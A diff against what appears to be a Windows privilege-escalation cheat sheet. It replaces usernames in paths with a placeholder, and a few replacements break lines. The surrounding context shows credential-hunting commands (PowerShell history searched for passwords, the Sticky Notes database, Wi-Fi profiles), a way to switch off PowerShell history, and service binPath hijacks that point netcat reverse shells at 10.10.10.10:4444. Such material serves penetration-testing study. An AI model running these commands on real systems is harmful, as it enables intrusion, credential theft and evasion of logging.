@@ -313,7 +313,7 @@ C:\Windows\System32\spool\printers
 C:\Windows\System32\spool\servers
 C:\Windows\tracing
 C:\Windows\Temp
-C:\Users\Public
+C:\Users\<USER>
 C:\Windows\Tasks
 C:\Windows\System32\tasks
 C:\Windows\SysWOW64\tasks
@@ -548,7 +548,7 @@ cls & echo. & for /f "tokens=4 delims=: " %a in ('netsh wlan show profiles ^| fi
 
 ### Sticky Notes passwords
 
-The sticky notes app stores it's content in a sqlite db located at `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`
+The sticky notes app stores it's content in a sqlite db located at `C:\Users\<USER>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`
 
 ### Passwords stored in services
 
@@ -575,7 +575,7 @@ Disable Powershell history: `Set-PSReadlineOption -HistorySaveStyle SaveNothing`
 
 ```powershell
 type %userprofile%\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
-type C:\Users\swissky\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+type C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
 type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 cat (Get-PSReadlineOption).HistorySavePath
 cat (Get-PSReadlineOption).HistorySavePath | sls passw
@@ -584,7 +584,7 @@ cat (Get-PSReadlineOption).HistorySavePath | sls passw
 ### Powershell Transcript
 
 ```xml
-C:\Users\<USERNAME>\Documents\PowerShell_transcript.<HOSTNAME>.<RANDOM>.<TIMESTAMP>.txt
+C:\Users\<USER>\Documents\PowerShell_transcript.<HOSTNAME>.<RANDOM>.<TIMESTAMP>.txt
 C:\Transcripts\<DATE>\PowerShell_transcript.<HOSTNAME>.<RANDOM>.<TIMESTAMP>.txt
 ```
 
@@ -711,8 +711,8 @@ Prerequisite: Service account
 ```powershell
 PS C:\Windows\system32> sc.exe stop UsoSvc
 PS C:\Windows\system32> sc.exe config usosvc binPath="C:\Windows\System32\spool\drivers\color\nc.exe 10.10.10.10 4444 -e cmd.exe"
-PS C:\Windows\system32> sc.exe config UsoSvc binpath= "C:\Users\mssql-svc\Desktop\nc.exe 10.10.10.10 4444 -e cmd.exe"
-PS C:\Windows\system32> sc.exe config UsoSvc binpath= "cmd /C C:\Users\nc.exe 10.10.10.10 4444 -e cmd.exe"
+PS C:\Windows\system32> sc.exe config UsoSvc binpath= "C:\Users\<USER>\Desktop\nc.exe 10.10.10.10 4444 -e cmd.exe"
+PS C:\Windows\system32> sc.exe config UsoSvc binpath= "cmd /C C:\Users\<USER> 10.10.10.10 4444 -e cmd.exe"
 PS C:\Windows\system32> sc.exe qc usosvc
 [SC] QueryServiceConfig SUCCESS
 
@@ -720,7 +720,7 @@ SERVICE_NAME: usosvc
         TYPE               : 20  WIN32_SHARE_PROCESS 
         START_TYPE         : 2   AUTO_START  (DELAYED)
         ERROR_CONTROL      : 1   NORMAL
-        BINARY_PATH_NAME   : C:\Users\mssql-svc\Desktop\nc.exe 10.10.10.10 4444 -e cmd.exe
+        BINARY_PATH_NAME   : C:\Users\<USER>\Desktop\nc.exe 10.10.10.10 4444 -e cmd.exe
         LOAD_ORDER_GROUP   : 
         TAG                : 0
         DISPLAY_NAME       : Update Orchestrator Service
@@ -794,7 +794,7 @@ wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
 
 Binary `bash.exe` can also be found in `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe`
 
-Alternatively you can explore the `WSL` filesystem in the folder `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
+Alternatively you can explore the `WSL` filesystem in the folder `C:\Users\<USER>\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
 
 ## EoP - Unquoted Service Paths
 
@@ -982,7 +982,7 @@ Look for vuln drivers loaded, we often don't spend enough time looking at this:
 * Native binary: DriverQuery.exe
 
 ```powershell
-PS C:\Users\Swissky> driverquery.exe /fo table /si
+PS C:\Users\<USER> driverquery.exe /fo table /si
 Module Name  Display Name           Driver Type   Link Date
 ============ ====================== ============= ======================
 1394ohci     1394 OHCI Compliant Ho Kernel        12/10/2006 4:44:38 PM
@@ -1000,7 +1000,7 @@ ADP80XX      ADP80XX                Kernel        4/9/2015 4:49:48 PM
 * [matterpreter/OffensiveCSharp/DriverQuery](https://github.com/matterpreter/OffensiveCSharp/tree/master/DriverQuery)
 
 ```powershell
-PS C:\Users\Swissky> DriverQuery.exe --no-msft
+PS C:\Users\<USER> DriverQuery.exe --no-msft
 [+] Enumerating driver services...
 [+] Checking file signatures...
 Citrix USB Filter Driver
